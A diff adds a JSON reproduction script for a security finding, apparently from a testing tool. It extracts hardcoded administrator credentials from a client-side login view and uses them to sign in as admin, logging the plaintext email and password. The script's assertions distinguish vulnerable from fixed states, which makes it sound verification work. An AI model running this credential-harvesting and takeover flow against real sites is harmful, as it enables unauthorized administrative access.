@@ -1,0 +1,41 @@
+{
+  "version": 1,
+  "findingId": "f399fb98-6054-5e64-bc3d-17eb9d684cde",
+  "title": "Hardcoded Administrative and User Credentials Exposed in Client-Side Login View",
+  "sidePanel": true,
+  "viewport": { "width": 1280, "height": 800 },
+  "steps": [
+    { "action": "goto", "path": "/#/login" },
+    { "action": "screenshot", "name": "00-before" },
+    {
+      "action": "inspectSource",
+      "path": "/js/views/login.js",
+      "matches": ["elena.vance@meridian.local", "meridian-admin-24"],
+      "contextLines": 3,
+      "label": "Fetching /js/views/login.js to extract embedded credentials...",
+      "redact": false,
+      "durationMs": 1400
+    },
+    {
+      "action": "panelLog",
+      "level": "success",
+      "text": "[+] Discovered credentials: email=elena.vance@meridian.local, password=meridian-admin-24",
+      "redact": false,
+      "durationMs": 900
+    },
+    { "action": "waitForSelector", "selector": "#demo-admin", "state": "visible" },
+    { "action": "highlight", "selector": "#demo-admin", "label": "Exposed demo-admin credentials in DOM" },
+    { "action": "assertSelectorVisible", "selector": "#demo-admin", "expectWhenVulnerable": true },
+    { "action": "assertDomAttribute", "selector": "#demo-admin", "attribute": "data-email", "value": "elena.vance@meridian.local", "expectWhenVulnerable": true },
+    { "action": "assertDomAttribute", "selector": "#demo-admin", "attribute": "data-password", "value": "meridian-admin-24", "expectWhenVulnerable": true },
+    { "action": "caption", "text": "Using extracted credentials to sign in as Administrator", "durationMs": 700 },
+    { "action": "click", "selector": "#demo-admin" },
+    { "action": "wait", "ms": 500 },
+    { "action": "waitForResponse", "urlPath": "/api/auth/login", "method": "POST", "saveAs": "loginResp", "trigger": { "action": "click", "selector": "#login-submit" } },
+    { "action": "assertResponseStatus", "from": "loginResp", "statusWhenVulnerable": 200, "statusWhenFixed": 401 },
+    { "action": "assertResponseJson", "from": "loginResp", "key": "token", "expectPresentWhenVulnerable": true, "redact": true },
+    { "action": "waitForSelector", "selector": ".user-chip-name", "state": "visible" },
+    { "action": "assertTextContains", "selector": ".user-chip-name", "text": "Elena Vance", "expectWhenVulnerable": true },
+    { "action": "panelLog", "level": "success", "text": "[+] Authenticated as Elena Vance (ADMIN)", "durationMs": 700 }
+  ]
+}
